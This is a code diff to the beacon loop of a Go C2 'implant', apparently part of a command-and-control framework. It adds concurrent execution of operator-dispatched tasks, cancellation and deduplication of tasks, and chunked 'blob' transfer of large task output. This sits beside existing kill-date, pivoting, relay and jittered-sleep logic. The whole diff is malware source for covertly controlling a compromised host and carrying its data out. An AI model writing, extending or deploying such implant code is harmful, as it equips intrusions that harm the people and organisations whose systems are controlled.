@@ -71,11 +71,37 @@ func main() {
 
 func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 	ring := newExecutedRing(128)
+	cancelled := newBoundedIDSet(256)
+	rt := newTaskRuntime(ctx, executeTaskContext, cancelled, int(c.cfg.MaxConcurrentTasks))
+	defer rt.Close()
 	pivots := newImplantPivot(logger)
+	blobOut := newBlobOutbox()
 	var pending []*pb.TaskResult
 	var pendingControls []*pb.ControlMessage
 	backoff := time.Second
 	const maxBackoff = 15 * time.Second
+
+	// queueResult records a finished result in the dedupe ring. Small results
+	// ride inline in the next poll bundle; large ones start a chunked blob
+	// transfer instead so the poll body stays well under the carrier cap.
+	queueResult := func(res *pb.TaskResult) {
+		ring.Put(res)
+		if blobOut.ShouldStream(len(res.GetPayload())) {
+			blobOut.Enqueue(res)
+			logger.Info("task result queued for blob transfer", "task_id", res.GetTaskId(), "bytes", len(res.GetPayload()))
+			return
+		}
+		pending = append(pending, res)
+	}
+
+	// drainCompleted moves finished task results from the runtime into the
+	// poll loop's own ring/pending state (single writer: the poll loop).
+	drainCompleted := func() {
+		for _, res := range rt.Drain() {
+			queueResult(res)
+			logger.Info("task completed", "task_id", res.GetTaskId(), "error_code", res.GetErrorCode().String())
+		}
+	}
 
 	for {
 		if ctx.Err() != nil {
@@ -84,6 +110,7 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 		if c.cfg.KillDateReached(time.Now()) {
 			return errors.New("implant: kill date reached")
 		}
+		drainCompleted()
 		if c.sessionID == "" {
 			if err := c.handshake(ctx); err != nil {
 				if ctx.Err() != nil {
@@ -105,7 +132,15 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 
 		outFrames := pivots.DrainOutbound(32, 256<<10)
 		outFrames = append(outFrames, l3Relays.DrainOutbound(32, 256<<10)...)
-		bundle, err := buildPollBundle(c, pending, pendingControls, outFrames)
+		blobControls, blobFrames := blobOut.Collect()
+		controls := pendingControls
+		if len(blobControls) > 0 {
+			controls = make([]*pb.ControlMessage, 0, len(pendingControls)+len(blobControls))
+			controls = append(controls, pendingControls...)
+			controls = append(controls, blobControls...)
+		}
+		outFrames = append(outFrames, blobFrames...)
+		bundle, err := buildPollBundle(c, pending, controls, outFrames)
 		if err != nil {
 			return err
 		}
@@ -113,6 +148,8 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 		if errors.Is(err, errTransportLost) {
 			logger.Warn("transport lost; re-handshaking")
 			pivots.CloseAll()
+			rt.AbortAll()
+			blobOut.OnTransportLost()
 			c.resetTransport()
 			continue
 		}
@@ -127,6 +164,8 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 			continue
 		}
 		pending = nil
+		pendingControls = nil
+		drainCompleted()
 
 		for _, frame := range resp.GetFrames() {
 			if frame.GetHeader().GetType() == pb.FrameType_FRAME_TYPE_CONTROL {
@@ -135,10 +174,15 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 					logger.Warn("bad control frame", "err", err)
 					continue
 				}
+				blobOut.HandleControl(&cm)
 				if upd := cm.GetUpdateEndpoints(); upd != nil {
 					c.SetEndpoints(upd.GetEndpoints())
 					logger.Info("endpoints updated", "count", len(upd.GetEndpoints()),
 						"generation", upd.GetRolloutGeneration())
+					continue
+				}
+				if replies := handleTaskControl(&cm, ring, cancelled, rt); len(replies) > 0 {
+					pendingControls = append(pendingControls, replies...)
 				}
 				continue
 			}
@@ -162,22 +206,41 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 				logger.Warn("bad task dispatch", "err", err)
 				continue
 			}
-			if cached := ring.Get(dispatch.GetTaskId()); cached != nil {
-				pending = append(pending, cached)
+			id := dispatch.GetTaskId()
+			if rt.IsCancelled(id) {
+				logger.Info("task dispatch skipped: cancelled before execution", "task_id", id)
 				continue
 			}
-			result := executeTask(dispatch.GetTaskId(), dispatch.GetCapabilityId(), dispatch.GetParams())
-			ring.Put(result)
-			pending = append(pending, result)
-			logger.Info("task executed", "task_id", dispatch.GetTaskId(), "capability", dispatch.GetCapabilityId(),
-				"error_code", result.GetErrorCode().String())
+			if cached := ring.Get(id); cached != nil {
+				queueResult(cached)
+				continue
+			}
+			outcome, immediate := rt.Submit(&dispatch)
+			switch outcome {
+			case submitQueued:
+				logger.Info("task accepted", "task_id", id, "capability", dispatch.GetCapabilityId())
+			case submitDuplicate:
+				logger.Info("duplicate task dispatch ignored", "task_id", id)
+			case submitCancelled:
+				logger.Info("task dispatch skipped: cancelled", "task_id", id)
+			case submitQueueFull:
+				queueResult(immediate)
+				logger.Warn("task queue full", "task_id", id, "capability", dispatch.GetCapabilityId())
+			}
 		}
+		drainCompleted()
 
-		if len(pending) > 0 || len(pendingControls) > 0 || pivots.Active() > 0 || pivots.Pending() || l3Relays.Busy() {
-			if !sleepCtx(ctx, 50*time.Millisecond) {
+		if len(pending) > 0 || len(pendingControls) > 0 || blobOut.Pending() || pivots.Active() > 0 || pivots.Pending() || l3Relays.Busy() {
+			if !sleepCtxOrWake(ctx, rt.Wake(), 50*time.Millisecond) {
 				return nil
 			}
-		} else if !profileSleep(ctx, jitteredSleep(c)) {
+		} else if rt.Active() {
+			// Work is in progress: keep polling so cancellation and probes
+			// reach the target promptly without busy-looping.
+			if !sleepCtxOrWake(ctx, rt.Wake(), 500*time.Millisecond) {
+				return nil
+			}
+		} else if !profileSleep(ctx, rt.Wake(), jitteredSleep(c)) {
 			return nil
 		}
 	}
@@ -260,6 +323,24 @@ func sleepCtx(ctx context.Context, d time.Duration) bool {
 	select {
 	case <-ctx.Done():
 		return false
+	case <-timer.C:
+		return true
+	}
+}
+
+// sleepCtxOrWake waits up to d, returning early (true) when the runtime
+// signals that a task finished. It returns false only when ctx is done.
+func sleepCtxOrWake(ctx context.Context, wake <-chan struct{}, d time.Duration) bool {
+	if d <= 0 {
+		return ctx.Err() == nil
+	}
+	timer := time.NewTimer(d)
+	defer timer.Stop()
+	select {
+	case <-ctx.Done():
+		return false
+	case <-wake:
+		return true
 	case <-timer.C:
 		return true
 	}
